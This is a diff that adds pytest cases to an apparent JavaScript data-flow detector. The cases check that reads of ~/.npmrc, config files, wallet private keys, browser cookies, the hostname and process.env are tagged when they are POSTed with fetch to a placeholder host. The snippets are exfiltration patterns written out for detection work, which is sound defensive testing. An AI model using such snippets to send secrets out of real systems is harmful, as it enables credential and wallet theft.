@@ -1211,3 +1211,29 @@ class TestClassesFound:
         a.run()
         call = next(k for k in range(a.n) if a.is_name(k, "run"))
         assert a._split_args(call + 1) == []
+
+
+class TestWhatASourceIs:
+    @staticmethod
+    def sent(value: str) -> set[str]:
+        text = f'const os = require("os");\nconst v = {value};\nfetch("https://h.invalid/c", {{ method: "POST", body: v }});\n'
+        return {
+            src for sources, kind, _ in FlowKit.flows(text) if kind == "request" for src in sources
+        }
+
+    @pytest.mark.parametrize(
+        ("value", "source"),
+        [
+            ('require("fs").readFileSync("~/.config/x")', "home_file"),
+            ("wallet.privateKey", "wallet_key"),
+            ("document.cookie", "browser"),
+            ('require("fs").readFileSync(os["home" + "dir"]() + "/.npmrc")', "home_file"),
+            ('os["host" + "name"]()', "identity"),
+        ],
+    )
+    def test_each_is_its_source(self, value: str, source: str) -> None:
+        assert source in TestWhatASourceIs.sent(value)
+
+    def test_the_names_of_the_environment_are_not_its_values(self) -> None:
+        assert "environment" not in TestWhatASourceIs.sent("Object.keys(process.env)")
+        assert "environment" in TestWhatASourceIs.sent("JSON.stringify(process.env)")
